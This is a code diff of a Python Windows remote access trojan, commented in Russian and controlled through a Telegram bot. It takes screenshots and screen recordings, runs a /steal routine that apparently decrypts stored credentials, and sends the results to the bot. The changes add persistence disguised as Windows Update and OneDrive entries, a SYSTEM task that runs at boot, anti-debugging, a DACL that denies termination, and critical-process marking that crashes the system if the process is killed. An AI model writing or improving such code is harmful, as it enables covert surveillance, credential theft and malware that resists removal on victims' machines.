@@ -24,6 +24,7 @@ import psutil
 import win32crypt
 import win32api
 import win32con
+import win32event
 import win32security
 from Crypto.Cipher import AES
 from PIL import ImageGrab
@@ -36,28 +37,65 @@ ALLOWED_USER = None
 
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
+_PC_NUMBER = None
+
+# ================= НОМЕР ПК =================
+
+def get_computer_number():
+    global _PC_NUMBER
+    if _PC_NUMBER is not None:
+        return _PC_NUMBER
+    try:
+        appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
+        cfg_dir = os.path.join(appdata, "Microsoft", "Windows", "Caches")
+        os.makedirs(cfg_dir, exist_ok=True)
+        cfg_file = os.path.join(cfg_dir, "win_id.dat")
+        if os.path.exists(cfg_file):
+            with open(cfg_file, "r", encoding="utf-8") as f:
+                data = f.read().strip()
+                if data.isdigit() and 1000 <= int(data) <= 9999:
+                    _PC_NUMBER = int(data)
+                    return _PC_NUMBER
+        import uuid, random
+        raw = socket.gethostname() + str(uuid.getnode()) + str(time.time())
+        num = (abs(hash(raw)) % 9000) + 1000
+        with open(cfg_file, "w", encoding="utf-8") as f:
+            f.write(str(num))
+        _PC_NUMBER = num
+        return num
+    except Exception:
+        _PC_NUMBER = 1000
+        return 1000
+
+# ================= SINGLE INSTANCE =================
+
+def is_already_running():
+    try:
+        win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
+        if win32api.GetLastError() == 183:  # ERROR_ALREADY_EXISTS
+            return True
+    except Exception:
+        pass
+    return False
 
 # ================= КРИТИЧНОСТЬ + ЗАЩИТА =================
 
 def hide_and_protect():
-    """Скрыть окно, защитить процесс от завершения, сделать критичным"""
+    critical = False
     try:
         kernel32 = ctypes.windll.kernel32
         ntdll = ctypes.windll.ntdll
 
-        # 1) скрыть консоль
         hwnd = kernel32.GetConsoleWindow()
         if hwnd:
             ctypes.windll.user32.ShowWindow(hwnd, 0)
 
-        # 2) скрыть поток от отладчиков
         h_thread = kernel32.GetCurrentThread()
         try:
             ntdll.NtSetInformationThread(h_thread, 0x11, None, 0)
         except Exception:
             pass
 
-        # 3) DACL: запретить PROCESS_TERMINATE
         pid = os.getpid()
         try:
             h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
@@ -74,28 +112,43 @@ def hide_and_protect():
         except Exception:
             pass
 
-        # 4) приоритет Realtime
         try:
             psutil.Process(pid).nice(psutil.REALTIME_PRIORITY_CLASS)
         except Exception:
             pass
 
-        # 5) не выгружать при логоффе
         try:
             kernel32.SetProcessShutdownParameters(0x4FF, 0)
         except Exception:
             pass
 
-        # 6) критичный процесс: попытка завершения = BSOD
         try:
             ntdll.RtlSetProcessIsCritical(1, 0, 0)
+            critical = True
         except Exception:
-            pass
+            critical = False
     except Exception:
         pass
+    return critical
+
+def block_terminate_self():
+    while True:
+        try:
+            pid = os.getpid()
+            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
+            dacl = win32security.ACL()
+            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
+            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            win32security.SetSecurityInfo(
+                h_proc, win32security.SE_KERNEL_OBJECT,
+                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+            )
+            win32api.CloseHandle(h_proc)
+        except Exception:
+            pass
+        time.sleep(30)
 
 def unset_critical_and_cleanup():
-    """Снимает критичность, чистит копии/автозагрузку/задачу и завершает процесс"""
     try:
         ctypes.windll.ntdll.RtlSetProcessIsCritical(0, 0, 0)
     except Exception:
@@ -143,6 +196,21 @@ def unset_critical_and_cleanup():
         pass
 
     try:
+        import winreg
+        key = winreg.OpenKey(
+            winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Run",
+            0, winreg.KEY_SET_VALUE
+        )
+        try:
+            winreg.DeleteValue(key, "WindowsUpdate")
+        except Exception:
+            pass
+        winreg.CloseKey(key)
+    except Exception:
+        pass
+
+    try:
         cfg_file = os.path.join(appdata, "Microsoft", "Windows", "Caches", "win_id.dat")
         if os.path.exists(cfg_file):
             os.remove(cfg_file)
@@ -150,29 +218,11 @@ def unset_critical_and_cleanup():
         pass
 
     try:
-        send_message("🧹 /close: копии, автозагрузка и задача удалены. Процесс завершён.")
+        send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Копии, автозагрузка и задача удалены. Выход.")
     except Exception:
         pass
     time.sleep(1)
     os._exit(0)
-
-def block_terminate_self():
-    """Перепроверяет DACL каждые 30 секунд"""
-    while True:
-        try:
-            pid = os.getpid()
-            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
-            dacl = win32security.ACL()
-            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
-            win32security.SetSecurityInfo(
-                h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
-            )
-            win32api.CloseHandle(h_proc)
-        except Exception:
-            pass
-        time.sleep(30)
 
 # ================= TELEGRAM =================
 
@@ -603,17 +653,31 @@ def do_steal():
 # ================= КОМАНДЫ =================
 
 def handle_command(text):
-    t = text.strip().lower()
-    if t.startswith("/screen"):
+    t = text.strip()
+    low = t.lower()
+
+    if low.startswith("/screen"):
         data = take_screenshot()
         if data:
             send_screenshot(data)
-    elif t.startswith("/gs"):
+        return
+
+    if low.startswith("/gs"):
         threading.Thread(target=record_screen, args=(30, 10), daemon=True).start()
-    elif t.startswith("/steal"):
+        return
+
+    if low.startswith("/steal"):
         threading.Thread(target=do_steal, daemon=True).start()
-    elif t.startswith("/close"):
-        threading.Thread(target=unset_critical_and_cleanup, daemon=True).start()
+        return
+
+    if low.startswith("/close"):
+        parts = t.split()
+        my_num = get_computer_number()
+        if len(parts) >= 2 and parts[1].isdigit():
+            target = int(parts[1])
+            if target == my_num:
+                threading.Thread(target=unset_critical_and_cleanup, daemon=True).start()
+        return
 
 # ================= POLLING =================
 
@@ -644,27 +708,7 @@ def poll_loop():
                 handle_command(text)
         time.sleep(1)
 
-# ================= АВТОЗАПУСК / SYSTEM / НОМЕР ПК =================
-
-def get_computer_number():
-    try:
-        appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
-        cfg_dir = os.path.join(appdata, "Microsoft", "Windows", "Caches")
-        os.makedirs(cfg_dir, exist_ok=True)
-        cfg_file = os.path.join(cfg_dir, "win_id.dat")
-        if os.path.exists(cfg_file):
-            with open(cfg_file, "r", encoding="utf-8") as f:
-                data = f.read().strip()
-                if data.isdigit():
-                    return int(data)
-        import uuid
-        raw = socket.gethostname() + str(uuid.getnode())
-        num = abs(hash(raw)) % 9000 + 1000
-        with open(cfg_file, "w", encoding="utf-8") as f:
-            f.write(str(num))
-        return num
-    except Exception:
-        return 0
+# ================= АВТОЗАПУСК / SYSTEM =================
 
 def ensure_copies():
     if not getattr(sys, "frozen", False):
@@ -696,8 +740,8 @@ def install_as_scheduled_task():
     try:
         subprocess.run(
             ["schtasks", "/Create", "/TN", "WindowsUpdateTask",
-             "/TR", f'"{exe}"', "/SC", "ONLOGON", "/RU", "SYSTEM",
-             "/RL", "HIGHEST", "/F"],
+             "/TR", f'"{exe}"', "/SC", "ONSTART",
+             "/RU", "SYSTEM", "/RL", "HIGHEST", "/F"],
             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, check=True
         )
         subprocess.run(
@@ -711,6 +755,18 @@ def install_as_scheduled_task():
 def add_to_startup():
     if not getattr(sys, "frozen", False):
         return
+
+    # если задача SYSTEM уже есть — не дублируем
+    try:
+        r = subprocess.run(
+            ["schtasks", "/Query", "/TN", "WindowsUpdateTask"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
+        )
+        if r.returncode == 0:
+            return
+    except Exception:
+        pass
+
     startup = os.path.join(
         os.environ.get("APPDATA", ""),
         "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
@@ -726,15 +782,24 @@ def add_to_startup():
             pass
 
     copies = ensure_copies()
-    if not copies:
-        return
-    target = copies[0]
+    target = copies[0] if copies else sys.executable
 
     bat = os.path.join(startup, "OneDriveSync.bat")
     try:
         with open(bat, "w") as f:
             f.write(f'@echo off\nstart "" "{target}"\n')
         subprocess.run(["attrib", "+h", bat], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    except Exception:
+        pass
+
+    try:
+        import winreg
+        key = winreg.CreateKey(
+            winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Run"
+        )
+        winreg.SetValueEx(key, "WindowsUpdate", 0, winreg.REG_SZ, target)
+        winreg.CloseKey(key)
     except Exception:
         pass
 
@@ -757,14 +822,29 @@ def notify_startup():
         f"✅ ПК #{num} запустился\n"
         f"🖥 {host}\n"
         f"🌐 {ip}\n"
-        f"📁 Копии для восстановления:\n" + "\n".join(copies)
+        f"📁 Копии:\n" + "\n".join(copies)
     )
 
 def main():
-    if getattr(sys, "frozen", False) and ctypes.windll.shell32.IsUserAnAdmin():
-        install_as_scheduled_task()
+    if is_already_running():
+        os._exit(0)
 
-    hide_and_protect()
+    is_admin = False
+    try:
+        is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
+    except Exception:
+        pass
+
+    if getattr(sys, "frozen", False):
+        if is_admin:
+            install_as_scheduled_task()
+        else:
+            send_message("⚠️ Запуск без прав администратора. Критичность и SYSTEM-задача не установлены.")
+
+    critical = hide_and_protect()
+    if not critical:
+        send_message("⚠️ Критичность (RtlSetProcessIsCritical) не установлена — нужны права SYSTEM/админа.")
+
     threading.Thread(target=block_terminate_self, daemon=True).start()
     add_to_startup()
     notify_startup()
